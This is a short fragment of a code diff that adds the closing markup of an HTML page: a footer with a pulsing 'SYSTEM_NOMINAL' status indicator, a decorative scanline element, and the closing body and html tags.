+    </div>
+    <div class="flex items-center gap-1">
+        <span class="size-2 bg-primary rounded-full animate-pulse"></span>
+        <span>SYSTEM_NOMINAL</span>
+    </div>
+</footer>
+
+
+    <div class="scanline top-0 left-0"></div>
+    </body>
+</html>
